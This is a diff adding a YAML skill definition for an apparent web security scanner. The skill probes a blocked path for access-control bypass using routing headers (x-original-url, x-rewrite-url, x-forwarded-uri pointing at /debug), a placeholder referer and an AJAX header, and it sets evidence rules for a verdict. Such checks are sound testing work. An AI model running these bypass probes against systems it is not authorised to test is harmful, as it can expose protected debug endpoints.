@@ -1,0 +1,67 @@
+# A skill that runs: byp-debug-url-header, produced by the skill compiler.
+#
+# Verdict needs the /debug baseline blocked (4xx) and a variant returning protected content, both quoted. The referer variant carries a fixed placeholder origin and only catches gates that accept any referer; refuses to claim access from body-length differences.
+name: byp-debug-url-header
+version: 1
+domain: web
+description: Probes /debug (a debug endpoint) through routing-header shapes (x-original-url, x-rewrite-url,
+  x-forwarded-uri) plus referer-gated and AJAX-gated variants.
+inputs:
+- name: target
+  kind: url
+  required: true
+  help: the site root, for example https://host
+- name: path
+  kind: path
+  required: false
+  default: ''
+  help: the path the server refuses, for example /admin
+steps:
+- id: baseline
+  tool: http
+  args:
+    url: '{target}{path}'
+- id: v1
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      x-original-url: /debug
+- id: v2
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      x-rewrite-url: /debug
+- id: v3
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      x-forwarded-uri: /debug
+- id: v4
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      referer: https://self.local/debug
+- id: v5
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      x-requested-with: XMLHttpRequest
+proof:
+  kind: records
+  record_kind: http
+  min: 2
+allowed_tools:
+- http
+rule:
+  kind: status_bypass
+  baseline: baseline
+  check_id: web-byp-debug-url-header
+  severity: medium
+notes: Verdict needs the /debug baseline blocked (4xx) and a variant returning protected content, both
+  quoted. The referer variant carries a fixed placeholder origin and only catches gates that accept any
+  referer; refuses to claim access from body-length differences.
